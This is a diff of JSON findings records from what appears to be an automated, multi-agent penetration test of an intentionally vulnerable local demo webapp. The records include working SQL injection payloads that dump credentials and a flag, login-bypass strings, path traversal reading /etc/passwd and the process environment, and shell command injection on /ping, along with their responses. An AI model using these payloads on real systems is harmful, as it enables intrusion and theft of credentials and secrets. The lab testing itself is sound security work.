+		],
+		"tags": [
+			"http-methods",
+			"error-handling"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:19",
+		"updated_at": "2026-12-14 20:10:19",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_1696f0a0",
+		"summary": "Reflected XSS could not be demonstrated on /search, /login or /ping; output escaping and text/plain content types block it.",
+		"detail": "(1) /search never echoes q into the response (only DB rows, html.escape'd). (2) /login success echoes row username/role but through html.escape(): marker \u003cb\u003eRSXMARKER123 returned as \u0026lt;b\u0026gt;RSXMARKER123. (3) /ping echoes raw command output but with Content-Type: text/plain, so a modern browser will not parse it as HTML. The only unescaped HTML sink is the stored comment body on /, which cannot be tested because data writes are prohibited.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "POST /login username=' AND 1=0 UNION SELECT 1,'\u003cb\u003eRSXMARKER123','r' --  password=x\n-\u003e \u003cp\u003eWelcome, \u0026lt;b\u0026gt;RSXMARKER123 (r).\u003c/p\u003e\nGET /search?q=no_such_note -\u003e \u003ch1\u003eSearch\u003c/h1\u003e\u003cul\u003e\u003c/ul\u003e  (no reflection of q)\nGET /ping?host=127.0.0.1;echo RSXMARKER123 -\u003e Content-Type: text/plain; charset=utf-8 / body \"127.0.0.1\\nRSXMARKER123\"",
+		"asset_ids": [
+			"ast_c93d7c04",
+			"ast_6f1c8a56",
+			"ast_21a41152"
+		],
+		"tags": [
+			"xss",
+			"negative-result"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:16",
+		"updated_at": "2026-12-14 20:10:16",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_260113a2",
+		"summary": "No open redirect and no Host-header injection: the Host header is ignored and only hardcoded relative links/redirects are emitted.",
+		"detail": "The only redirect emitted by the application is the hardcoded Location: / in handle_comment(). A request with Host: evil.example.com returned an identical 1188-byte body with relative only links (/search, /download, /ping, /comment, /login); no absolute URL is generated from the Host header, so host-header injection / open redirect is not possible. The Host value was not reflected anywhere.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "curl -sS -i -H 'Host: evil.example.com' http://127.0.0.1:18080/ -\u003e HTTP/1.0 200 OK, Content-Length: 1188, body identical to baseline, no evil.example.com occurrence",
+		"asset_ids": [
+			"ast_3dc3a850"
+		],
+		"tags": [
+			"open-redirect",
+			"host-header",
+			"negative-result"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:16",
+		"updated_at": "2026-12-14 20:10:16",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_3193498e",
+		"summary": "No session, cookie or token is issued by /login and no endpoint enforces authorization; there is no protected area to reach after a login bypass.",
+		"detail": "Source shows handle_login() only renders a greeting and never calls set_cookie or records authentication state; do_GET/do_POST perform no authorization check on any route. Login responses carry no Set-Cookie header. Practical impact of the login bypass is therefore credential/oracle disclosure, not access to protected functionality.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "HTTP/1.0 200 OK / Server: exocomp-demo-webapp/1.0 Python/3.12.13 / Date / Content-Type: text/plain; charset=utf-8 / Content-Length: 398  (no Set-Cookie, no session token)\nGET /comment -\u003e 404 \"not found\"; GET /login -\u003e 404 \"not found\"; POST /search -\u003e 404 \"not found\"",
+		"asset_ids": [
+			"ast_c93d7c04",
+			"ast_3dc3a850"
+		],
+		"tags": [
+			"no-session",
+			"authorization"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:13",
+		"updated_at": "2026-12-14 20:10:13",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_cad3a7cb",
+		"summary": "/search SQLi is not only error-based: UNION SELECT extracts arbitrary DB data (users, secrets/flag, sqlite_master schema).",
+		"detail": "UNION injection on /search returned the full users table (admin/admin/admin, alice/wonderland/user), the secrets table flag, and the full sqlite_master schema. This materially escalates the wave-1 finding fnd_0240baab, which was recorded as error-based only.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /search?q=' AND 1=0 UNION SELECT id,'[users]'||username, password||'('||role||')' FROM users -- \n-\u003e \u003cli\u003e#1 \u003cstrong\u003e[users]admin\u003c/strong\u003e: admin(admin)\u003c/li\u003e\u003cli\u003e#2 \u003cstrong\u003e[users]alice\u003c/strong\u003e: wonderland(user)\u003c/li\u003e\nGET /search?q=' AND 1=0 UNION SELECT 1,'[schema]', group_concat(name||':'||sql) FROM sqlite_master WHERE type='table' -- \n-\u003e users, notes, secrets, comments, sqlite_sequence schemas",
+		"asset_ids": [
+			"ast_6f1c8a56",
+			"ast_39ea726e"
+		],
+		"tags": [
+			"sqli",
+			"union",
+			"evidence-strengthening"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:13",
+		"updated_at": "2026-12-14 20:10:13",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_6b872791",
+		"summary": "POST /login performs raw string-interpolated SQL on both username and password and the query result is echoed, giving a boolean/error oracle.",
+		"detail": "handle_login() interpolates both username and password unescaped into SELECT id, username, role FROM users WHERE username = '{u}' AND password = '{p}'. Successful row is rendered as Welcome, {username} ({role}).",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "POST /login username=admin password=wrongpassword -\u003e \"Invalid credentials.\" (baseline)\nPOST /login username=' OR '1'='1' -- password=x -\u003e \"Welcome, admin (admin).\"\nPOST /login username=alice password=' OR '1'='1 -\u003e \"Welcome, admin (admin).\"\nPOST /login username=admin' password=x -\u003e HTTP 500 \"SQL error: unrecognized token: \\\"x'\\\"\"",
+		"asset_ids": [
+			"ast_c93d7c04",
+			"ast_cab75a92"
+		],
+		"tags": [
+			"sqli",
+			"auth-bypass"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:10",
+		"updated_at": "2026-12-14 20:10:10",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_d6ef9ca9",
+		"summary": "SQLite users table contains plaintext credentials admin/admin (role admin) and alice/wonderland (role user); default admin/admin authenticates successfully.",
+		"detail": "Hardcoded in init_db(): (1,'admin','admin','admin') and (2,'alice','wonderland','user'). Plaintext comparison, no hashing. A single credential check (no wordlist, no brute force) with username=admin password=admin returned \"Welcome, admin (admin).\" Confirms default credentials are live.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -sS -i -X POST --data-urlencode username=admin --data-urlencode password=admin http://127.0.0.1:18080/login\nHTTP/1.0 200 OK ... \u003cp\u003eWelcome, admin (admin).\u003c/p\u003e",
+		"asset_ids": [
+			"ast_c93d7c04",
+			"ast_9c558c78"
+		],
+		"tags": [
+			"credentials",
+			"hardcoded"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:10",
+		"updated_at": "2026-12-14 20:10:10",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_0320394f",
+		"summary": "Application source is at /app/server.py and was read in full via the /download traversal (9910 bytes, no authentication).",
+		"detail": "GET /download?file=/proc/self/cmdline returns the NUL-separated argv of the server process; BASE_DIR is /app, FILES_DIR is /app/files, DB_PATH is /tmp/app.db, FLAG_PATH is /tmp/flag.txt, FLAG is read from env DEMO_FLAG. Full source saved to ./work/disc2-web/scans/dl-server.py.txt and excerpted in ./work/disc2-web/scans/ev-source-excerpts.md.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -sS 'http://127.0.0.1:18080/download?file=/proc/self/cmdline'\n-\u003e python  /app/server.py\ncurl -sS 'http://127.0.0.1:18080/download?file=/app/server.py'\n-\u003e HTTP/1.0 200 OK, 9910 bytes of Python source",
+		"asset_ids": [
+			"ast_568923b8",
+			"ast_b382103e"
+		],
+		"tags": [
+			"source-disclosure",
+			"path-traversal"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:08",
+		"updated_at": "2026-12-14 20:10:08",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_244b0140",
+		"summary": "The application secret DEMO_FLAG=EXOCOMP{webapp_path_traversal} is readable unauthenticated from /proc/self/environ, /tmp/flag.txt and the DB secrets table.",
+		"detail": "DEMO_FLAG is present in three places, all reachable unauthenticated: (a) process environment via /download?file=/proc/self/environ, (b) /tmp/flag.txt via /download?file=/tmp/flag.txt, (c) SQLite table secrets via UNION injection on /search. Confirms /etc/passwd traversal (wave 1) extends to application secrets.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -sS 'http://127.0.0.1:18080/download?file=/proc/self/environ' -\u003e ...DEMO_FLAG=EXOCOMP{webapp_path_traversal}...\ncurl -sS 'http://127.0.0.1:18080/download?file=/tmp/flag.txt' -\u003e EXOCOMP{webapp_path_traversal}\n/search?q=' AND 1=0 UNION SELECT id,'[secrets]',flag FROM secrets --  -\u003e \u003cli\u003e#1 \u003cstrong\u003e[secrets]\u003c/strong\u003e: EXOCOMP{webapp_path_traversal}\u003c/li\u003e",
+		"asset_ids": [
+			"ast_568923b8"
+		],
+		"tags": [
+			"secret-disclosure",
+			"path-traversal",
+			"sqli"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:08",
+		"updated_at": "2026-12-14 20:10:08",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_1e8145f0",
+		"summary": "webresearcher skipped: custom demo app, no public CVEs, external internet out of granted scope",
+		"detail": "Target is a custom 'exocomp-demo-webapp/1.0' with no public CVEs (vulnx/CVE mapping returned none), and external internet is outside the granted network scope (127.0.0.1 only). No public-advisory research is applicable, so a webresearcher contractor is not needed.",
+		"kind": "constraint",
+		"confidence": "inferred",
+		"tags": [
+			"tooling",
+			"scope",
+			"cve"
+		],
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 20:08:24",
+		"updated_at": "2026-12-14 20:08:24",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_3acb7d97",
+		"summary": "Human declined any data writes to the target; no POST /comment; stored XSS left as unverified hypothesis",
+		"detail": "Human declined authorization to write any data to the target. Therefore POST /comment will not be exercised, and stored XSS (fct_03abfff1) remains an unverified hypothesis. Testers must use read-only / non-persistent interactions only.",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "humans.Choose answer: \"No — do not write any data to the target; leave stored XSS as an unverified hypothesis\"",
+		"tags": [
+			"roe",
+			"constraint",
+			"no-write"
+		],
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 20:08:24",
+		"updated_at": "2026-12-14 20:08:24",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_301800d9",
+		"summary": "Shared findings store already contained 4 candidate findings that this scanner did not create",
+		"detail": "When this agent listed findings after importing the nuclei output, the store contained 4 additional candidate findings it did not create (fnd_35d21755 cleartext login over HTTP, fnd_1a794aa0 missing CSRF token on POST forms, fnd_cc5b1b7c missing security response headers, fnd_0daf548e server banner/interpreter version disclosure), presumably from another contractor working the same target. This agent created only fnd_1daed55f (command injection), fnd_269dca93 (path traversal), fnd_0240baab (SQLi) and the 3 nuclei-imported info candidates.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "findings.List -\u003e 10 findings, of which 4 have no evidence bound by this agent and unknown source.",
+		"tags": [
+			"findings-store",
+			"coordination"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 20:06:47",
+		"updated_at": "2026-12-14 20:06:47",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_6f7d47d1",
+		"summary": "nuclei info/low run completed: 12 info-severity matches only, no exploitable template hits",
+		"detail": "nuclei v3.11.1 with nuclei-templates v10.5.4, 4532 templates loaded, finished in 10m with 3774 HTTP requests and 12 matcher hits, all severity=info: http/misconfiguration/http-missing-security-headers (9 matcher names), http/technologies/tech-detect#python, http/miscellaneous/form-detection. No medium/high/critical template matched, no CVE template matched (expected for a custom Python app that publishes no product banner). findings.Import produced 3 new candidate findings (scan scn_932d7c39a757) and skipped 9 as duplicates of findings already present in the shared store.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "nuclei log: \"[INF] Scan completed in 10m. 12 matches found.\" ; findings.Import -\u003e Imported 3 candidates, skipped 9 duplicates, 0 invalid results (scan scn_932d7c39a757)",
+		"tags": [
+			"nuclei",
+			"negative-result",
+			"info-only"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 20:06:45",
+		"updated_at": "2026-12-14 20:06:45",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_74511fdf",
+		"summary": "HEAD is not implemented (501); only GET and POST are supported by the handler",
+		"detail": "HEAD /healthz returns HTTP 501 \"Unsupported method ('HEAD')\"; OPTIONS /search and TRACE / also return 501. This further confirms a Python stdlib http.server handler that only implements do_GET/do_POST. Not a vulnerability by itself but constrains scanner coverage (any tool relying on HEAD/OPTIONS will misdetect the service).",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -sS -I http://127.0.0.1:18080/healthz -\u003e HTTP/1.0 501 Unsupported method ('HEAD')",
+		"asset_ids": [
+			"ast_6925081f"
+		],
+		"tags": [
+			"http-methods",
+			"tooling"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 20:06:36",
+		"updated_at": "2026-12-14 20:06:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_b540031f",
+		"summary": "Scope note: nuclei expanded one template target to 127.0.0.1:5814 (connection refused, permanently skipped)",
+		"detail": "During the nuclei info/low run (4532 templates, -etags intrusive,dos,fuzz,brute-force,headless), nuclei expanded the target to 127.0.0.1:5814 for a template that supplies its own port (log: \"Skipped 127.0.0.1:5814 from target list as found unresponsive permanently ... https://127.0.0.1:5814/autopass ... connection refused\"). The connection was refused, no interaction beyond a single TCP connect attempt occurred, and nuclei permanently skipped that address. This is an artifact of nuclei port-bearing templates, not an intentional scan of another port; the scope boundary (127.0.0.1:18080 only) was otherwise respected. Future runs will use -t http/... or -u with explicit templates to avoid port expansion.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "nuclei stderr: [INF] Skipped 127.0.0.1:5814 from target list as found unresponsive permanently: Get \"https://127.0.0.1:5814/autopass\": cause=\"port closed or filtered\" chain=\"connection refused\"",
+		"tags": [
+			"scope",
+			"tooling",
+			"limitation",
+			"nuclei"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 20:04:42",
+		"updated_at": "2026-12-14 20:04:42",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_03abfff1",
+		"summary": "Hypothesis (untested): /comment may allow stored XSS - not submitted to avoid persistent state changes",
+		"detail": "The index renders stored comments as raw HTML markup in the handler (\u003cstrong\u003e{author}\u003c/strong\u003e: {body}) with no HTML escaping observed in the template, and POST /comment accepts author+body with no CSRF token. A stored XSS is therefore plausible. The scanner deliberately did not submit the form to avoid creating persistent data; the reproducer should confirm escaping and CSRF behaviour by posting a benign marker payload.",
+		"kind": "observation",
+		"confidence": "unverified",
+		"evidence": "Index body: \u003cli\u003e\u003cstrong\u003edemo\u003c/strong\u003e: Hello from the demo webapp.\u003c/li\u003e ; form markup has no csrf/hidden token field",
+		"asset_ids": [
+			"ast_dda22487",
+			"ast_2b789ffb"
+		],
+		"tags": [
+			"xss",
+			"hypothesis",
+			"needs-verification"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 20:00:16",
+		"updated_at": "2026-12-14 20:00:16",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_cfac66f7",
+		"summary": "Sandbox root for programs is /tmp/mydemo-flash/work/recon-web; ./scans paths resolve inside it",
+		"detail": "ffuf reported the resolved wordlist path as /tmp/mydemo-flash/work/recon-web/scans/wordlist-recon.txt, confirming the agent sandbox root is /tmp/mydemo-flash/work/recon-web and that scanner output relative paths (./scans/...) land in the agent sandbox.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "ffuf JSON config.inputproviders[0].value = \"/tmp/mydemo-flash/work/recon-web/scans/wordlist-recon.txt\"",
+		"tags": [
+			"tooling",
+			"sandbox"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:36",
+		"updated_at": "2026-12-14 19:58:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_ea5fc631",
+		"summary": "Tooling limitation: scanner arguments containing \"/\" that are not valid URLs are rewritten to sandbox-relative paths",
+		"detail": "programs.Execute/shell.Open rewrite any argument that contains a path separator and is not a parseable URL to a sandbox-relative path. Observed: katana -cs \"http://127.0.0.1:18080.*\" was delivered as \"./http:/127.0.0.1:18080.*\", which resulted in an empty crawl. Workaround: rely on katana's default host-based scope (rdn = 127.0.0.1) and keep the target URL without a trailing path. Same constraint applies to regex/DSL flags that contain \"/\" (e.g. nuclei -fuzz, ffuf -e). Plain URLs (http://127.0.0.1:18080/...) and ./relative paths are passed through correctly.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "katana -cs \"http://127.0.0.1:18080.*\" -\u003e log line \"katana -u http://127.0.0.1:18080 -d 3 ... -cs ./http:/127.0.0.1:18080.*\" and 0 endpoints ; re-run without -cs -\u003e 4 endpoints",
+		"tags": [
+			"tooling",
+			"limitation"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:36",
+		"updated_at": "2026-12-14 19:58:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_2e5c5695",
+		"summary": "vulnx: no CVE mapping for exocomp-demo-webapp/1.0 or Python 3.12.13 (custom app, no public CVEs)",
+		"detail": "vulnx v2.0.2 (search API, no API key configured =\u003e rate limited) was queried for \"python 3.12.13\" (no results), \"CPython\" (output written to ./scans/vulnx-cpython.json) and \"exocomp-demo-webapp\". The product name query only returned unrelated full-text matches (Monoscope, OpenEMR, CRMEB, Telerik Blazor demo, Linux kernel SCSI demo-mode, etc.) which do not relate to this target. Conclusion: Python 3.12.13 has no published CVE in the queried index and the custom app \"exocomp-demo-webapp 1.0\" has no public CVE/product mapping.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "vulnx search --json \"python 3.12.13\" -\u003e \"No results found for query\" ; vulnx search --json \"exocomp-demo-webapp\" -\u003e 444 unrelated docs, no matching product",
+		"tags": [
+			"vulnx",
+			"cve-mapping",
+			"negative-result"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:33",
+		"updated_at": "2026-12-14 19:58:33",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_835e47b7",
+		"summary": "Content discovery negative results: no /admin, /api, /swagger, /graphql, robots.txt, sitemap.xml, .env, .git, static assets or backup files",
+		"detail": "ffuf over a 69-entry recon wordlist (./scans/wordlist-recon.txt) at 20 req/s returned 64x 404 and only 5x 200: /, /search, /download, /ping, /healthz. All 404 responses are identical (10 bytes \"not found\"), so there is no soft-404 ambiguity. No admin, api, swagger, graphql, docs, robots.txt, sitemap.xml, favicon.ico, .env, .git/HEAD, static, uploads, backup or index.php was found.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "./scans/ffuf.json (68 requests + 1 empty baseline) ; ./scans/ffuf-filtered.json keeps the 5 non-404 hits",
+		"asset_ids": [
+			"ast_6925081f"
+		],
+		"tags": [
+			"content-discovery",
+			"negative-result"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:33",
+		"updated_at": "2026-12-14 19:58:33",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_001ccc68",
+		"summary": "Undocumented /healthz endpoint returns 200 \"ok\" without authentication",
+		"detail": "/healthz is not linked from the application UI and was only found through ffuf content discovery (2-word list, 69 candidates). It returns HTTP 200 text/plain with a 3 byte body \"ok\" and no authentication.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "ffuf scan ./scans/ffuf.json -\u003e 200 http://127.0.0.1:18080/healthz length=3 ; curl -i /healthz -\u003e 200 \"ok\"",
+		"asset_ids": [
+			"ast_a47dac8a"
+		],
+		"tags": [
+			"content-discovery",
+			"undocumented"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:30",
+		"updated_at": "2026-12-14 19:58:30",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_d34ad2aa",
+		"summary": "/login and /comment are POST-only (GET -\u003e 404); /login returns a generic \"Invalid credentials.\" with no cookie/session",
+		"detail": "GET /login -\u003e 404 \"not found\"; GET /comment -\u003e 404 \"not found\". Both only exist for POST (they are form actions). POST /login with username=exocomp_probe\u0026password=[REDACTED] returned HTTP 200 with the message \"Invalid credentials.\", no Set-Cookie, no session identifier, no redirect. No user enumeration difference was observed. No CSRF token is present in either form. /comment was deliberately not submitted to avoid creating persistent data.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -X POST -d 'username=exocomp_probe\u0026password=[REDACTED] http://127.0.0.1:18080/login -\u003e 200 \"Invalid credentials.\" (no cookies); ffuf -\u003e /login 404, /comment 404",
+		"asset_ids": [
+			"ast_c93d7c04",
+			"ast_dda22487"
+		],
+		"tags": [
+			"auth",
+			"forms",
+			"post-only"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:30",
+		"updated_at": "2026-12-14 19:58:30",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_ba9f3806",
+		"summary": "Observation: /ping?host= is command-injectable (benign \"echo exocomp-probe\" executed)",
+		"detail": "GET /ping?host=127.0.0.1 returns \"127.0.0.1\\n\" (10 bytes), i.e. it echoes the supplied host. GET /ping?host=127.0.0.1%3Becho%20exocomp-probe returned \"127.0.0.1\\nexocomp-probe\\n\" (24 bytes), proving the host parameter is passed to a shell. Only a benign \"echo exocomp-probe\" was executed; no filesystem or state changes were made. Deeper exploitation / confirmation is left to the reproducer.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl 'http://127.0.0.1:18080/ping?host=127.0.0.1%3Becho%20exocomp-probe' -\u003e HTTP/1.0 200 OK, Content-Length: 24, body \"127.0.0.1\\nexocomp-probe\\n\"",
+		"asset_ids": [
+			"ast_21a41152"
+		],
+		"tags": [
+			"command-injection",
+			"poc",
+			"read-only"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:28",
+		"updated_at": "2026-12-14 19:58:28",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_beb6b1b1",
+		"summary": "Observation: /download?file= is path-traversal vulnerable (returned /etc/passwd contents)",
+		"detail": "GET /download?file=welcome.txt returns 48 bytes (\"Welcome to the exocomp-demos vulnerable webapp.\"). GET /download with no file parameter returns the same welcome.txt content. GET /download?file=../../../../etc/passwd returned HTTP 200, Content-Type application/octet-stream, 839 bytes of the host /etc/passwd (root, daemon, www-data, nobody entries). Read-only PoC, single request, no files were written or modified. Verification left to the reproducer.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl 'http://127.0.0.1:18080/download?file=../../../../etc/passwd' -\u003e HTTP/1.0 200 OK, Content-Length: 839, body \"root:x:0:0:root:/root:/bin/bash ... nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\"",
+		"asset_ids": [
+			"ast_b382103e"
+		],
+		"tags": [
+			"path-traversal",
+			"poc",
+			"read-only"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:28",
+		"updated_at": "2026-12-14 19:58:28",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_2fda34d5",
+		"summary": "No security response headers present on any endpoint",
+		"detail": "No security headers were returned on any observed response (no CSP, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, HSTS, no cookies at all). Responses only carry Server, Date, Content-Type, Content-Length. HTTP/1.0 with Connection: close.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "Response headers on GET / , /search, /download, /ping, /healthz: Server, Date, Content-Type, Content-Length only.",
+		"asset_ids": [
+			"ast_6925081f",
+			"ast_6f1c8a56"
+		],
+		"tags": [
+			"headers",
+			"hardening"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:25",
+		"updated_at": "2026-12-14 19:58:25",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_88174291",
+		"summary": "Observation: /search?q= throws a raw SQL error on a single quote (SQLite wording); q value is not reflected in HTML",
+		"detail": "GET /search?q=' responds 500 text/plain with body \"SQL error: unrecognized token: \\\"'\\\"\". The wording is characteristic of an unparameterised SQLite query. No query parameter value is echoed into the HTML (tested q=\u003cb\u003eexocompXss\u003c/b\u003e, response contained an empty \u003cul\u003e), so no reflected XSS was observed on /search. Search with no q returns all note rows (#1 Welcome, #2 TODO \"Find the hidden flag.\").",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl 'http://127.0.0.1:18080/search?q=%27' -\u003e HTTP/1.0 500 / \"SQL error: unrecognized token: \\\"'\\\"\" ; curl 'http://127.0.0.1:18080/search?q=%3Cb%3ExocompXss%3C%2Fb%3E' -\u003e 200 with empty result list",
+		"asset_ids": [
+			"ast_6f1c8a56"
+		],
+		"tags": [
+			"sqli",
+			"error-message",
+			"input-reflection"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:25",
+		"updated_at": "2026-12-14 19:58:25",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_c29bebdc",
+		"summary": "Target is an intentionally vulnerable demo webapp (Python http.server based), 5 GET routes + 2 POST forms",
+		"detail": "GET / returns 200 text/html, title \"Vulnerable Webapp\", heading \"Damn Vulnerable Webapp\", body text \"This is an intentionally insecure demo target. Find and exploit the bugs.\" Server header: exocomp-demo-webapp/1.0 Python/3.12.13. Index lists links to /search?q=Welcome, /download?file=welcome.txt, /ping?host=127.0.0.1 plus POST forms /comment (author,body) and /login (username,password). No JavaScript, no external assets, no API endpoints.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -sS -i http://127.0.0.1:18080/  -\u003e HTTP/1.0 200 OK / Server: exocomp-demo-webapp/1.0 Python/3.12.13 / 1188 bytes",
+		"asset_ids": [
+			"ast_6925081f",
+			"ast_11612d3e"
+		],
+		"tags": [
+			"app-identification",
+			"demo-target"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:23",
+		"updated_at": "2026-12-14 19:58:23",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_fc6ed562",
+		"summary": "Server is Python stdlib http.server (BaseHTTPRequestHandler): HTTP/1.0, Connection: close, 501 error page signature, no OPTIONS/TRACE",
+		"detail": "OPTIONS /search and TRACE / both return HTTP 501 with the standard Python http.server BaseHTTPRequestHandler error page (\"Error code: 501 / Message: Unsupported method ...\"). Responses are HTTP/1.0 with \"Connection: close\" and a \"Server: exocomp-demo-webapp/1.0 Python/3.12.13\" header. This indicates the app is a stdlib http.server BaseHTTPRequestHandler implementation, not a framework such as Flask/Django.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -X OPTIONS http://127.0.0.1:18080/search -\u003e 501 \"Unsupported method ('OPTIONS')\" ; curl -X TRACE http://127.0.0.1:18080/ -\u003e 501",
+		"asset_ids": [
+			"ast_6925081f",
+			"ast_cab75a92"
+		],
+		"tags": [
+			"tech-stack",
+			"http-server"
+		],
+		"source": "Declan Scanari",
+		"created_at": "2026-12-14 19:58:23",
+		"updated_at": "2026-12-14 19:58:23",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_f7bc3492",
+		"summary": "SQLite inference on the target came from another tester's SQL-error observation, not from my recon; left unverified.",
+		"detail": "Asset ast_0f9c182f \"SQLite (inferred)\" was created at 2026-12-14 19:57:26 by source \"curl\" with evidence \"GET /search?q=' -\u003e 500 'SQL error: unrecognized token\". This was NOT produced by my recon pass: every /search request I sent used the documented value q=Welcome and returned 200 with a rendered HTML note list. No SQL error string and no database fingerprint was observed by me. I did not send any quote/injection payload (that is exploitation, owned by the exploiter/reproducer role). The asset has been marked in_scope=true (it describes the in-scope service) with confidence downgraded to unverified and tagged not-recon-validated. Independent reproduction is required before this is treated as a fact, and it previously had no corresponding finding.",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "assets.Get ast_0f9c182f -\u003e source \"curl\", confidence \"inferred\", first_seen 2026-12-14 19:57:26. My only /search request: curl \"http://127.0.0.1:18080/search?q=Welcome\" -\u003e HTTP/1.0 200, 451 bytes, HTML list.\n\nExecuted reproduction (fnd_0240baab): GET /search?q=' -\u003e HTTP 500 \"SQL error: unrecognized token: \\\"'\\\"\" (SQLite wording), and GET /search?q=' UNION SELECT 999,'exocomp-union-proof','z'-- -\u003e HTTP 200 with the injected row rendered as \"#999 \u003cstrong\u003eexocomp-union-proof\u003c/strong\u003e: z\". The UNION payload and the \"--\" comment syntax are accepted, which is conclusive for SQLite. Test run exit code 0 (go -C ./work/repro-1 test -v -count=1 ./findings/fnd_0240baab/...).",
+		"asset_ids": [
+			"ast_0f9c182f",
+			"ast_0aa04089"
+		],
+		"tags": [
+			"handoff",
+			"unverified",
+			"cross-agent"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:57:46",
+		"updated_at": "2026-12-14 20:12:18",
+		"confirmed_at": "2026-12-14 20:12:18",
+		"confirmed_by": "Nikola Proofix"
+	},
+	{
+		"id": "fct_06a55954",
+		"summary": "Three parameters form the primary attack surface for follow-up exploitation testing (unvalidated).",
